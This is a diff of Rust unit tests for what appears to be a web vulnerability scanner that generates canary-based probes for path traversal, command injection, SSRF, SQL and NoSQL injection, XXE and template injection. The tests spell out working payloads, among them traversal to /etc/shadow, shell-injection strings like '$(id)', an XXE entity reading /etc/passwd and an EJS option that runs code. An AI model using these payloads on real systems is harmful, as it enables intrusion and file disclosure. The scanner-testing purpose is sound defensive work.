         // The present request places a climbing value as a single percent-encoded segment, so the
         // `/`-bearing traversal survives route matching.
-        assert_eq!(oracle.present.verb, "DELETE");
-        let seg = oracle
-            .present
+        assert_eq!(oracle.present[0].verb, "DELETE");
+        let seg = oracle.present[0]
             .target
             .strip_prefix("/deploy/skills/")
             .expect("payload fills the route slot");
@@ -4919,17 +5876,18 @@ mod tests {
         let oracle =
             delete_oracle(&p, &canary, 7).expect("an appended-field removal sink has an oracle");
         // The planted target is the leaf named by the appended field, not the tainted directory.
-        assert!(
-            oracle
-                .target_path
-                .starts_with(&format!("/tmp/{PLANTED_DIR}/"))
-        );
-        assert!(oracle.target_path.ends_with("/target"));
+        let target = &oracle.targets[0].path;
+        assert!(target.starts_with(&format!("/tmp/{PLANTED_DIR}/")));
+        assert!(target.ends_with("/target"));
         assert!(oracle.control_path.starts_with(&oracle.dir));
-        assert_ne!(oracle.target_path, oracle.control_path);
+        assert_ne!(*target, oracle.control_path);
+        assert_eq!((oracle.targets.len(), oracle.present.len()), (1, 1));
         // The tainted field climbs only to the planted directory (it does not itself end the path),
         // and the appended field carries the leaf name, so the join resolves to the planted target.
-        let body = oracle.present.body.expect("a body probe sends JSON");
+        let body = oracle.present[0]
+            .body
+            .clone()
+            .expect("a body probe sends JSON");
         assert!(body.contains("\"id\":\"target\""));
         assert!(!body.contains("\"id\":\"jsspector\""));
         assert!(body.contains(&format!("{PLANTED_DIR}/jss-del-tok-7\"")));
@@ -4955,15 +5913,53 @@ mod tests {
             delete_oracle(&p, &canary, 7).expect("an enumerated-removal sink has an oracle");
         // The target is a filter-matching child inside the enumerated directory; the control is a
         // sibling outside it, so it is never listed and survives.
-        assert!(oracle.target_path.ends_with("/jss-del-target.png"));
-        assert!(oracle.target_path.contains("jss-del-tok-7/0/"));
+        let target = &oracle.targets[0].path;
+        assert!(target.ends_with("/jss-del-target.png"));
+        assert!(target.contains("jss-del-tok-7/0/"));
         assert!(oracle.control_path.ends_with("/jss-del-keep"));
         assert!(!oracle.control_path.starts_with(&format!("{}/", oracle.dir)));
-        assert_ne!(oracle.target_path, oracle.control_path);
+        assert_ne!(*target, oracle.control_path);
+        assert_eq!((oracle.targets.len(), oracle.present.len()), (1, 1));
         // The appended directory segment is pinned to a numeric-safe value in the body.
-        let body = oracle.present.body.expect("a body probe sends JSON");
+        let body = oracle.present[0]
+            .body
+            .clone()
+            .expect("a body probe sends JSON");
         assert!(body.contains("\"version\":0"));
         assert!(body.contains(&format!("{PLANTED_DIR}/jss-del-tok-7\"")));
+    }
+
+    #[test]
+    fn a_delete_oracle_plants_the_ending_that_code_appends_and_a_folder() {
+        let canary = Canary::new("tok".to_owned());
+        let mut p = probe(
+            VulnClass::PathTraversal,
+            "/profiles/{id}",
+            Entry::PathParam("id".to_owned()),
+        );
+        p.method = Method::Delete;
+        p.removes = true;
+        p.read_filename_suffix = Some(".profile".to_owned());
+        let oracle = delete_oracle(&p, &canary, 7).unwrap();
+        let names: Vec<&str> = oracle
+            .targets
+            .iter()
+            .map(|it| it.path.rsplit('/').next().unwrap())
+            .collect();
+        assert_eq!(names[..3], ["target", "target.profile", "target.json"]);
+        let folders: Vec<&Planted> = oracle.targets.iter().filter(|it| it.folder).collect();
+        assert_eq!(folders.len(), 1);
+        assert!(folders[0].path.ends_with("jss-del-tok-7/folder"));
+        let asked: Vec<bool> = ["target", "folder"]
+            .iter()
+            .zip(&oracle.present)
+            .map(|(name, attempt)| attempt.target.ends_with(&format!("%2F{name}")))
+            .collect();
+        assert_eq!(asked, [true, true]);
+        // `fs.rmdir` takes an empty folder only.
+        p.removes_dir = true;
+        let oracle = delete_oracle(&p, &canary, 7).unwrap();
+        assert_eq!((oracle.targets.len(), oracle.targets[0].folder), (1, true));
     }
 
     #[test]
@@ -5051,6 +6047,34 @@ mod tests {
         assert_eq!(
             a[0].body.as_deref(),
             Some("{\"url\":\"http://jss-marker/tok-0\"}")
+        );
+    }
+
+    #[test]
+    fn a_url_that_a_pattern_only_reads_parts_of_is_also_sent_bare() {
+        // `url.match(/videos\.example\/(\w+)\/?$/)` picks out an id for one platform, and any
+        // other URL is fetched as it came.
+        let canary = Canary::new("tok".to_owned());
+        let mut p = probe(
+            VulnClass::Ssrf,
+            "/preview",
+            Entry::Body(Some("url".to_owned())),
+        );
+        p.text_wrap = Some(TextWrap {
+            prefix: "videos.example/".to_owned(),
+            suffix: "/".to_owned(),
+        });
+        let bodies: Vec<String> = attempts(&p, &canary, 0)
+            .into_iter()
+            .filter_map(|attempt| attempt.body)
+            .collect();
+        // Wrapped first, for a handler that cuts its URL out of that text; then as it is.
+        assert_eq!(
+            bodies,
+            [
+                "{\"url\":\"videos.example/http://jss-marker/tok-0/\"}",
+                "{\"url\":\"http://jss-marker/tok-0\"}",
+            ]
         );
     }
 
@@ -5246,6 +6270,7 @@ mod tests {
         p.multipart = Some(MultipartForm {
             fields: vec!["document".to_owned(), "note".to_owned()],
             file_fields: vec!["document".to_owned()],
+            document: None,
         });
         p.siblings = vec![("note".to_owned(), "required-note".to_owned())];
 
@@ -5364,6 +6389,127 @@ mod tests {
             payload.starts_with("$(")
                 && *signal == Signal::CommandOutputReached(canary.service_token(3))
         }));
+    }
+
+    #[test]
+    fn the_list_for_a_path_begins_with_every_ending() {
+        let canary = Canary::new("ending".to_owned());
+        let endings = PLANTED_SUFFIXES.iter().chain(PLANTED_MEDIA_SUFFIXES);
+        for entry in [
+            Entry::Query("name".to_owned()),
+            Entry::PathParam("name".to_owned()),
+            Entry::Body(Some("name".to_owned())),
+        ] {
+            let p = probe(VulnClass::PathTraversal, "/file/{name}", entry.clone());
+            let all = attempts(&p, &canary, 1);
+            let sorted = each_ending_first(all.clone());
+            assert_eq!(sorted.len(), all.len());
+            assert!(all.iter().all(|attempt| sorted.contains(attempt)));
+            for ending in endings.clone().filter(|ending| !ending.is_empty()) {
+                let at = sorted.iter().position(|attempt| {
+                    let text = format!("{}{:?}", attempt.target, attempt.body);
+                    text.contains(&format!("jss-canary-read{ending}"))
+                });
+                assert!(at.is_some_and(|at| at < 25), "{entry:?} {ending} {at:?}");
+            }
+        }
+    }
+
+    #[test]
+    fn the_attacks_for_a_place_in_a_path_climb_a_little_more_than_the_way_up() {
+        let canary = Canary::new("placed".to_owned());
+        let targets = |entry: Entry, path: &str, folders: usize| -> Vec<String> {
+            let p = probe(VulnClass::PathTraversal, path, entry);
+            paths_in_place(&p, folders, &canary)
+                .into_iter()
+                .map(|attempt| attempt.target)
+                .collect()
+        };
+        let query = targets(Entry::Query("name".to_owned()), "/file", 2);
+        assert_eq!(query.len(), 6);
+        assert_eq!(
+            query[..2],
+            [
+                format!("/file?name={}", encode("../../../../../etc/shadow")),
+                format!("/file?name={}", encode("/etc/shadow")),
+            ]
+        );
+        // One segment of the route, so its slashes are encoded.
+        let segment = targets(Entry::PathParam("name".to_owned()), "/file/{name}", 1);
+        assert_eq!(segment.len(), 6);
+        assert!(
+            segment
+                .iter()
+                .all(|target| target.matches('/').count() == 2)
+        );
+    }
+
+    #[test]
+    fn the_attacks_for_a_place_in_a_command_hold_no_sign_that_is_lost() {
+        let canary = Canary::new("placed".to_owned());
+        let values = |quote: Option<char>, lost: &str| -> Vec<String> {
+            let mut p = probe(
+                VulnClass::CommandInjection,
+                "/run",
+                Entry::Body(Some("name".to_owned())),
+            );
+            p.method = Method::Post;
+            p.cmd_quote = quote;
+            commands_in_place(&p, lost, &canary, 3)
+                .into_iter()
+                .map(|attempt| {
+                    let body: serde_json::Value =
+                        serde_json::from_str(&attempt.body.unwrap()).unwrap();
+                    body["name"].as_str().unwrap().to_owned()
+                })
+                .collect()
+        };
+        let bare = values(None, "");
+        assert_eq!(bare.len(), 3);
+        assert_eq!(bare[..2], ["x;id>&2;false;#", "x;id;#"]);
+        assert!(bare[2].contains("process.stdin"));
+        assert_eq!(values(Some('\''), "")[1], "'x;id;#");
+        // The start that is left, and only commands without the lost sign.
+        assert_eq!(values(None, ";")[0], "x&id #");
+        assert_eq!(values(None, ";&")[0], "x|id #");
+        assert_eq!(values(None, ";&|")[0], "x\nid\n#");
+        // The quote itself does not arrive, but a command inside of it is run too.
+        assert_eq!(values(Some('"'), "\"'")[1], "$(id)");
+        assert_eq!(values(Some('"'), "\"'$")[1], "`id`");
+        assert!(values(Some('"'), "\"$`").is_empty());
+    }
+
+    #[test]
+    fn a_fix_is_held_to_a_command_behind_every_separator() {
+        let canary = Canary::new("t".to_owned());
+        let p = probe(
+            VulnClass::CommandInjection,
+            "/run",
+            Entry::Query("host".to_owned()),
+        );
+        let all = attempts(&p, &canary, 0);
+        for proof in ["uid=", "id%7Cnode"] {
+            let shows = |attempt: &&Attempt| match &attempt.signal {
+                Signal::ResponseContains(expected) => expected == proof,
+                Signal::CommandOutputReached(_) => attempt.target.contains(proof),
+                _ => false,
+            };
+            let verified = all.iter().find(shows).unwrap();
+            let siblings = sibling_attempts(&p, verified, &canary);
+            for start in ["x%3B", "x%7C", "x%0A", "%24%28"] {
+                let start = format!("host={start}");
+                let found = siblings
+                    .iter()
+                    .any(|sibling| sibling.target.contains(&start));
+                let own = verified.target.contains(&start);
+                assert!(found || own, "{start} {siblings:#?}");
+            }
+            assert!(!siblings.contains(verified));
+            // A route that shows no output shows it for none of them.
+            let kind = std::mem::discriminant(&verified.signal);
+            let same = |other: &Attempt| std::mem::discriminant(&other.signal) == kind;
+            assert!(siblings.iter().all(same));
+        }
     }
 
     #[test]
@@ -5978,6 +7124,66 @@ mod tests {
     }
 
     #[test]
+    fn the_marker_file_is_planted_with_whatever_ending_the_handler_appends() {
+        let canary = Canary::new("tok".to_owned());
+        // `.log` and `.min.map` are not in the list that is planted ahead of time. The oracle names
+        // them, so the replay before and after a fix has to be able to plant them.
+        for ending in [".json", ".log", ".min.map", "_v2.html", "-draft"] {
+            let mut p = probe(
+                VulnClass::PathTraversal,
+                "/files/{name}",
+                Entry::PathParam("name".to_owned()),
+            );
+            p.read_filename_suffix = Some(ending.to_owned());
+            let named: Vec<String> = read_oracle(&p, &canary, 1)
+                .into_iter()
+                .filter_map(|oracle| match oracle.proof {
+                    ReadOracleProof::CraftedFixture { effective_path, .. } => Some(effective_path),
+                    ReadOracleProof::SensitiveFile { .. } => None,
+                })
+                .collect();
+            assert!(!named.is_empty(), "{ending}");
+            for path in named {
+                let contents = canary.fixture_contents(&path);
+                let contents = contents.unwrap_or_else(|| panic!("`{path}` was refused"));
+                let image = path.starts_with(&canary.planted_image_file());
+                assert_eq!(image, contents == PLANTED_IMAGE_PNG, "{path}");
+                assert_eq!(
+                    !image,
+                    String::from_utf8_lossy(&contents).contains("CANARY tok"),
+                    "{path}"
+                );
+            }
+        }
+        assert!(canary.is_planted_at_start("/tmp/jss-canary-read.json"));
+        assert!(!canary.is_planted_at_start("/tmp/jss-canary-read.log"));
+    }
+
+    #[test]
+    fn no_other_file_is_planted_for_a_read() {
+        let canary = Canary::new("tok".to_owned());
+        for path in [
+            "/etc/passwd",
+            "/tmp/other.log",
+            "/tmp/jss-canary-read/../../etc/cron.d/x",
+            "/tmp/jss-canary-read.log/../x",
+            "/tmp/jss-canary-read'; id; '",
+            "/tmp/jss-canary-read $(id)",
+            // The canary directory is a folder, not a file.
+            "/tmp/jss-canary-read.d",
+            "/tmp/jss-canary-read.d/",
+            "/tmp/jss-canary-read.d/../x",
+        ] {
+            assert_eq!(canary.fixture_contents(path), None, "{path}");
+        }
+        assert!(
+            canary
+                .fixture_contents("/tmp/jss-canary-read.d/session.json")
+                .is_some()
+        );
+    }
+
+    #[test]
     fn canary_is_planted_under_the_gz_precompressed_suffix() {
         // A precompressed-asset handler serves `<name>.gz` when the client asks for the bare
         // `<name>` (`express-static-gzip`, webpack `.gz` emits). The read oracles request the bare
@@ -5994,6 +7200,23 @@ mod tests {
             planted.iter().any(|p| p == "/tmp/jss-canary-read"),
             "{planted:?}"
         );
+    }
+
+    #[test]
+    fn a_condition_in_the_code_of_a_filter_holds_or_does_not() {
+        let probe = probe(
+            VulnClass::CodeInjection,
+            "/orders",
+            Entry::Query("id".to_owned()),
+        );
+        let ask = |quote, holds| filter_code_attempt(&probe, quote, 21, holds).1;
+        assert_eq!(ask(None, true), "0||[21]==21");
+        assert_eq!(ask(None, false), "0||[21]==22");
+        // `this.id === '<value>'` keeps its last quote.
+        assert_eq!(ask(Some('\''), true), "'||[21]=='21");
+        assert_eq!(ask(Some('"'), false), "\"||[21]==\"22");
+        let (attempt, _) = filter_code_attempt(&probe, None, 21, true);
+        assert!(attempt.target.starts_with("/orders?id=0"), "{attempt:?}");
     }
 
     #[test]
@@ -6341,15 +7564,48 @@ mod tests {
         });
 
         let case = sql_cases(&p, &canary, 7).expect("SQL plan produces a differential");
-        assert_eq!(case.computed, "jssqliabc123z7");
+        assert_eq!(case.computed, "jssqliabc123483385794");
         assert!(!case.positive.target.contains(&case.computed));
         assert!(!case.negative.target.contains(&case.computed));
         assert!(case.positive.target.contains("%7C%7C"));
         assert_eq!(case.positive.body.as_deref(), Some("{\"id\":\"jsssent7\"}"));
         assert_eq!(case.negative.body, case.positive.body);
 
-        assert!("response jssqliabc123z7".contains(&case.computed));
+        assert!("response jssqliabc123483385794".contains(&case.computed));
         assert!(!"control response".contains(&case.computed));
+        // A page that shows the value without its signs has not worked anything out.
+        let shown = ["%27", "%7C", "%28", "%29", "%2A", "*"]
+            .iter()
+            .fold(case.positive.target.clone(), |text, sign| {
+                text.replace(sign, "")
+            });
+        assert!(shown.contains("jssqliabc1234827110014"), "{shown}");
+        assert!(!shown.contains(&case.computed));
+    }
+
+    #[test]
+    fn a_page_that_changes_by_chance_is_no_sql_difference() {
+        let stays = |page: &mut dyn FnMut(bool) -> &'static str| {
+            sql_difference_stays(|truth| Some(page(truth).to_owned()), "none", &[])
+        };
+        assert!(stays(&mut |truth| if truth { "ann" } else { "none" }));
+        assert!(!stays(&mut |_| "none"));
+        // One of two texts, as the bits of each number say: none of the 255 others may pass.
+        let passed = (0..256_u32)
+            .filter(|bits| {
+                let mut at = 0;
+                stays(&mut |_| {
+                    at += 1;
+                    if bits >> (at - 1) & 1 == 1 {
+                        "ann"
+                    } else {
+                        "none"
+                    }
+                })
+            })
+            .count();
+        assert_eq!(passed, 1);
+        assert!(!sql_difference_stays(|_| None, "none", &[]));
     }
 
     #[test]
@@ -6854,6 +8110,18 @@ mod tests {
             );
         }
         assert_eq!(benign(&p).target, "/login/done?next=%2Fjsspector");
+        // A repair is also tried with a tab after the first `/`, which a browser drops.
+        let verified = attempts
+            .iter()
+            .find(|a| a.target.contains("next=%2F%2F"))
+            .unwrap();
+        let siblings = sibling_attempts(&p, verified, &canary);
+        assert!(
+            siblings
+                .iter()
+                .any(|a| a.target.contains("next=%2F%09%2Fabc123")),
+            "{siblings:?}"
+        );
     }
 
     #[test]
@@ -6948,5 +8216,226 @@ mod tests {
         field.method = Method::Post;
         let in_field = &attempts(&field, &canary, 1)[0];
         assert!(benign_from_verified_xxe(in_field).is_none());
+    }
+
+    /// A document that a route takes as a file: a form with that file, by the field of the route or
+    /// the usual ones, and the same form with a harmless document for the controls.
+    #[test]
+    fn an_xxe_document_can_be_an_uploaded_file() {
+        let canary = Canary::new("tok".to_owned());
+        let mut p = probe(VulnClass::Xxe, "/feed", Entry::Body(None));
+        p.method = Method::Post;
+        let form = |fields: &[&str]| {
+            Some(MultipartForm {
+                fields: Vec::new(),
+                file_fields: Vec::new(),
+                document: Some(super::super::plan::Document {
+                    name: "jsspector.xml".to_owned(),
+                    fields: fields.iter().map(|&f| f.to_owned()).collect(),
+                }),
+            })
+        };
+        p.multipart = form(&["feed"]);
+        p.siblings = vec![("note".to_owned(), "n".to_owned())];
+        let sent = attempts(&p, &canary, 1);
+        assert_eq!(sent.len(), 3);
+        let body = sent[0].body.as_deref().unwrap();
+        assert!(
+            content_type(&sent[0])
+                .unwrap()
+                .starts_with("multipart/form-data")
+        );
+        let head =
+            "name=\"feed\"; filename=\"jsspector.xml\"\r\nContent-Type: text/xml\r\n\r\n<?xml";
+        assert!(body.contains(head), "{body}");
+        assert!(body.contains("file:///etc/passwd"), "{body}");
+        assert!(body.contains("name=\"note\"\r\n\r\nn\r\n"), "{body}");
+        let twin = benign_from_verified_xxe(&sent[0]).unwrap();
+        assert_eq!(twin.headers, sent[0].headers);
+        for control in [twin.body.as_deref(), benign(&p).body.as_deref()] {
+            let control = control.unwrap();
+            assert!(control.contains(XXE_BENIGN_DOCUMENT), "{control}");
+            assert!(control.contains("filename=\"jsspector.xml\""), "{control}");
+            assert!(!control.contains("<!"), "{control}");
+            assert!(control.ends_with("--\r\n"), "{control}");
+        }
+        p.multipart = form(&["file", "upload"]);
+        assert_eq!(attempts(&p, &canary, 1).len(), 6);
+    }
+
+    /// What proves that code left `notevil` is an effect in the program: a sum is what it is for.
+    #[test]
+    fn code_for_notevil_has_to_get_out_of_it() {
+        let canary = Canary::new("tok".to_owned());
+        let mut p = probe(
+            VulnClass::CodeInjection,
+            "/order",
+            Entry::Body(Some("lines".to_owned())),
+        );
+        p.method = Method::Post;
+        let sums = |p: &Probe| {
+            let sent = attempts(p, &canary, 1).into_iter();
+            sent.filter(|a| matches!(a.signal, Signal::ComputedResponse { .. }))
+                .count()
+        };
+        assert!(sums(&p) > 0);
+        p.through = Through::Notevil;
+        assert_eq!(sums(&p), 0);
+        let sent = attempts(&p, &canary, 1);
+        assert_eq!(sent.len(), 3);
+        assert!(matches!(sent[2].signal, Signal::FileWritten(_)));
+        for attempt in &sent {
+            let body = json(attempt.body.as_deref());
+            let code = body["lines"].as_str().unwrap();
+            assert!(code.contains("getOwnPropertyDescriptor"), "{code}");
+        }
+    }
+
+    /// A layout is a file with an ending, below the folder of the views.
+    #[test]
+    fn a_layout_climbs_from_the_views_to_a_file_with_an_ending() {
+        let canary = Canary::new("tok".to_owned());
+        let layout = Entry::Body(Some("layout".to_owned()));
+        let mut p = probe(VulnClass::PathTraversal, "/page", layout);
+        p.method = Method::Post;
+        p.through = Through::PageLayout;
+        let sent = attempts(&p, &canary, 1);
+        assert!(!sent.is_empty());
+        for attempt in &sent {
+            let body = json(attempt.body.as_deref());
+            let path = body["layout"].as_str().unwrap();
+            assert!(path.starts_with("../../../"), "{path}");
+            assert!(path.contains("tmp/jss-canary-read."), "{path}");
+            assert_eq!(attempt.signal, Signal::InResponse);
+        }
+    }
+
+    /// The options of EJS stand below Express's own settings, and take more than one of them.
+    #[test]
+    fn an_option_of_ejs_carries_code_beside_the_one_that_uses_it() {
+        let canary = Canary::new("tok".to_owned());
+        let option = |name: &str| format!("/settings/view options/{name}");
+        let mut p = probe(
+            VulnClass::TemplateInjection,
+            "/page",
+            Entry::Body(Some(option("escapeFunction"))),
+        );
+        p.method = Method::Post;
+        p.through = Through::EjsOption;
+        p.siblings = vec![(option("client"), "true".to_owned())];
+        let sent = attempts(&p, &canary, 1);
+        assert_eq!(sent.len(), 2);
+        let body = json(sent[1].body.as_deref());
+        let options = &body["settings"]["view options"];
+        let code = options["escapeFunction"].as_str().unwrap();
+        assert!(code.starts_with("1;return "), "{code}");
+        assert!(code.contains("/etc/passwd"), "{code}");
+        assert!(!options["client"].is_null(), "{body}");
+        p.method = Method::Get;
+        p.entry = Entry::Query(option("escapeFunction"));
+        let target = &attempts(&p, &canary, 1)[1].target;
+        let decoded = percent_decoded(target);
+        assert!(
+            decoded.contains("settings[view options][escapeFunction]=1;return ")
+                && decoded.contains("settings[view options][client]=true"),
+            "{decoded}"
+        );
+    }
+
+    fn json(text: Option<&str>) -> serde_json::Value {
+        serde_json::from_str(text.unwrap()).unwrap()
+    }
+
+    #[test]
+    fn a_nested_field_is_sent_inside_its_object() {
+        use serde_json::json;
+        let body = |name: &str| Entry::Body(Some(name.to_owned()));
+        let mut p = probe(VulnClass::PathTraversal, "/a", body("/options/dir"));
+        p.method = Method::Post;
+        p.siblings = vec![
+            ("options".to_owned(), r#"{"mode":"a"}"#.to_owned()),
+            ("id".to_owned(), "7".to_owned()),
+        ];
+        let sent = benign_with_value(&p, "x");
+        assert_eq!(
+            json(sent.body.as_deref()),
+            json!({"options": {"dir": "x", "mode": "a"}, "id": 7})
+        );
+        assert_eq!(
+            json(without_value(&p).unwrap().body.as_deref()),
+            json!({"options": {"mode": "a"}, "id": 7})
+        );
+        assert_eq!(
+            urlencoded_twin(&sent).unwrap().body.as_deref(),
+            Some("id=7&options%5Bdir%5D=x&options%5Bmode%5D=a")
+        );
+        // In a form.
+        p.multipart = Some(super::super::plan::MultipartForm {
+            fields: vec!["options".to_owned()],
+            file_fields: Vec::new(),
+            document: None,
+        });
+        let form = benign_with_value(&p, "x").body.unwrap();
+        assert!(
+            form.contains("name=\"options[dir]\"\r\n\r\nx\r\n"),
+            "{form}"
+        );
+        assert!(!form.contains("name=\"options\""), "{form}");
+        // A list, and an object as JSON text.
+        p.multipart = None;
+        p.siblings.clear();
+        p.entry = body("/files/0/path");
+        let sent = benign_with_value(&p, "x").body;
+        assert_eq!(json(sent.as_deref()), json!({"files": [{"path": "x"}]}));
+        p.entry = body("/filter/{}/dir");
+        let sent = benign_with_value(&p, "jss-1/x");
+        assert_eq!(
+            json(sent.body.as_deref()),
+            json!({"filter": r#"{"dir":"jss-1/x"}"#})
+        );
+        // A control differs in the value alone.
+        let control = replace_value_containing(&sent, "jss-1", "y", Signal::InResponse).unwrap();
+        assert_eq!(
+            json(control.body.as_deref()),
+            json!({"filter": r#"{"dir":"y"}"#})
+        );
+    }
+
+    #[test]
+    fn a_nested_parameter_is_sent_as_a_query_has_it() {
+        let query = |name: &str| Entry::Query(name.to_owned());
+        let mut p = probe(VulnClass::PathTraversal, "/a", query("/filter/dir"));
+        p.siblings = vec![("id".to_owned(), "7".to_owned())];
+        assert_eq!(
+            benign_with_value(&p, "x").target,
+            "/a?filter%5Bdir%5D=x&id=7"
+        );
+        assert_eq!(without_value(&p).unwrap().target, "/a?id=7");
+        p.siblings.clear();
+        p.entry = query("/filter/{}/dir");
+        let sent = benign_with_value(&p, "jss-1/x");
+        assert_eq!(sent.target, "/a?filter=%7B%22dir%22%3A%22jss-1%2Fx%22%7D");
+        let control = replace_value_containing(&sent, "jss-1", "y", Signal::InResponse).unwrap();
+        assert_eq!(control.target, "/a?filter=%7B%22dir%22%3A%22y%22%7D");
+    }
+
+    #[test]
+    fn an_operator_stands_where_the_nested_field_is() {
+        use serde_json::json;
+        let entry = Entry::Body(Some("/login/email".to_owned()));
+        let mut p = probe(VulnClass::NosqlInjection, "/a", entry);
+        p.method = Method::Post;
+        p.siblings = vec![("login".to_owned(), r#"{"pin":1}"#.to_owned())];
+        let cases = nosql_cases(&p, &Canary::new("jsstest".to_owned()), 1);
+        let sent = json(cases[0].match_all.body.as_deref());
+        assert_eq!(
+            sent,
+            json!({"login": {"email": {"$ne": cases[0].absent}, "pin": 1}})
+        );
+        p.siblings.clear();
+        p.entry = Entry::Query("/login/email".to_owned());
+        let cases = nosql_cases(&p, &Canary::new("jsstest".to_owned()), 1);
+        let target = format!("/a?login%5Bemail%5D%5B%24ne%5D={}", cases[0].absent);
+        assert_eq!(cases[0].match_all.target, target);
     }
 }
